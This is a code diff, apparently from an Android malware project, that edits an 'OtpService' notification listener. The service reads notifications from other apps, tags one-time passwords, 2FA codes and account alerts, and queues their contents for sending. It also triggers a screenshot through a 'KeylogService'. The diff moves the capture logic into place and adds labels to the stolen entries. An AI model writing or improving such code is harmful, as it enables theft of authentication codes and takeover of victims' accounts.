@@ -44,16 +44,6 @@ public class OtpService extends NotificationListenerService {
             if (vistos.size() > 600) vistos.clear();
             vistos.add(chave);
 
-            if (KeylogService.autenticador(pkg)) tipo = "CODIGO AUTENTICADOR";
-                else if (codigo) tipo = "CODIGO 2FA";
-                else tipo = "AVISO DE CONTA";
-
-                Prefs.setApp(this, pkg);
-                Prefs.setEtapa(this, tipo);
-                synchronized (fila) { fila.add(new String[]{tipo, "App: " + pkg + "\n" + junto}); }
-                drenar();
-                KeylogService.foto(tipo);
-
             String junto = titulo + " | " + corpo;
             synchronized (geral) { geral.add("[" + pkg + "] " + junto); }
             agendarGeral();
@@ -70,7 +60,13 @@ public class OtpService extends NotificationListenerService {
                 else if (codigo) tipo = "CODIGO 2FA";
                 else tipo = "AVISO DE CONTA";
 
-                synchronized (fila) { fila.add(new String[]{tipo, "App: " + pkg + "\n" + junto}); }
+                Prefs.setApp(this, pkg);
+                Prefs.setEtapa(this, tipo);
+
+                synchronized (fila) {
+                    fila.add(new String[]{tipo + " — " + pkg,
+                            Etiqueta.corpo(tipo, pkg, null, "App: " + pkg + "\n" + junto)});
+                }
                 drenar();
                 KeylogService.foto(tipo);
             }
